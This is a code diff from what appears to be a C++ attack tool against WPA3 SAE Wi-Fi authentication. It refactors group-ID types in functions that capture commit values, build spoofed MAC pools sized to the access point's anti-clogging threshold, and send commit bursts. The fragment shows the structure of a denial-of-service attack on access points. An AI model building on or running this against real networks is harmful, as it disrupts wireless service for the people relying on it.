@@ -20,7 +20,6 @@
 #include "system/firmware/ath9k_htc.h"
 #include "system/hw_capabilities.h"
 #include "system/utils.h"
-
 using namespace std;
 using namespace std::chrono;
 
@@ -42,7 +41,7 @@ struct AttackPlan {
 	optional<int> actual_acm_threshold;
 	int pool_size = 0;
 	vector<MacAddr> mac_pool;
-	vector<uint16_t> available_groups;
+	vector<sae_defs::SaeGroup> available_groups;
 	unordered_map<uint16_t, vector<sae_helper::SAEPair>> pairs_per_group;
 };
 
@@ -100,7 +99,7 @@ static optional<int> read_actual_acm_threshold(const ActorPtr &ap, const int ass
 static unordered_map<sae_defs::SaeGroup, sae_helper::SAEPair> capture_commit_values(RunStatus &rs,
 	const ActorPtr &attacker, const ActorPtr &gc, const string &ssid, const MacAddr &ap_mac, const bool rotate_dh) {
 	log(LogLevel::INFO, "Capturing SAE commit values...");
-	if(rotate_dh) { return cookie_guzzler::get_commit_values_all_groups(rs, attacker.get(SK::iface), ap_mac); }
+	if(rotate_dh) { return cookie_guzzler::get_commit_values_all_groups(rs, attacker.get(SK::iface)); }
 	auto s = cookie_guzzler::get_commit_values(rs, gc.get(SK::iface), attacker.get(SK::iface), ssid, ap_mac, 30);
 	if(!s) { throw run_err("Failed to capture SAE commit values"); }
 	return { { s->group_id, std::move(*s) } };
@@ -111,7 +110,6 @@ static AttackPlan prepare_attack_plan(RunStatus &rs, const AttackSettings &setti
 	AttackPlan plan;
 	const auto ap_mac = ap.get(SK::mac);
 	plan.actual_acm_threshold = read_actual_acm_threshold(ap, settings.acm_threshold);
-
 	const auto sae_per_group = capture_commit_values(rs, attacker, gc, ssid, ap_mac, settings.rotate_dh_groups);
 	if(sae_per_group.empty()) { throw run_err("Failed to capture SAE commit values for any group"); }
 	for(const auto &[gid, pair]: sae_per_group) {
@@ -119,15 +117,13 @@ static AttackPlan prepare_attack_plan(RunStatus &rs, const AttackSettings &setti
 		log(LogLevel::INFO, "Group {}: scalar {} B, element {} B", gid, pair.scalar.size(), pair.element.size());
 	}
 	ranges::sort(plan.available_groups);
-	for(const uint16_t gid: plan.available_groups) {
+	for(const sae_defs::SaeGroup gid: plan.available_groups) {
 		if(settings.rotate_dh_groups) {
-			plan.pairs_per_group.emplace(gid,
-				cookie_guzzler::make_sae_commit_pairs(static_cast<sae_defs::SaeGroup>(gid), k_commit_pairs_per_group));
+			plan.pairs_per_group.emplace(gid, cookie_guzzler::make_sae_commit_pairs(gid, k_commit_pairs_per_group));
 		} else {
 			plan.pairs_per_group.emplace(gid, vector{ sae_per_group.at(gid) });
 		}
 	}
-
 	const int effective_acm_threshold = plan.actual_acm_threshold.value_or(settings.acm_threshold);
 	plan.pool_size = max(1, effective_acm_threshold - 1);
 	plan.mac_pool = build_mac_pool(rs, plan.pool_size, settings.use_connected_stas);
@@ -146,7 +142,6 @@ static size_t send_bursts(RunStatus &rs, const AttackSettings &settings, const A
 		commit_pairs_per_group,
 		plan.pool_size,
 		settings.burst_size);
-
 	vector<size_t> next_pair_idx(plan.available_groups.size(), 0);
 	size_t burst_idx = 0;
 	interruptible_sleep(seconds(settings.sleep_before_sec));
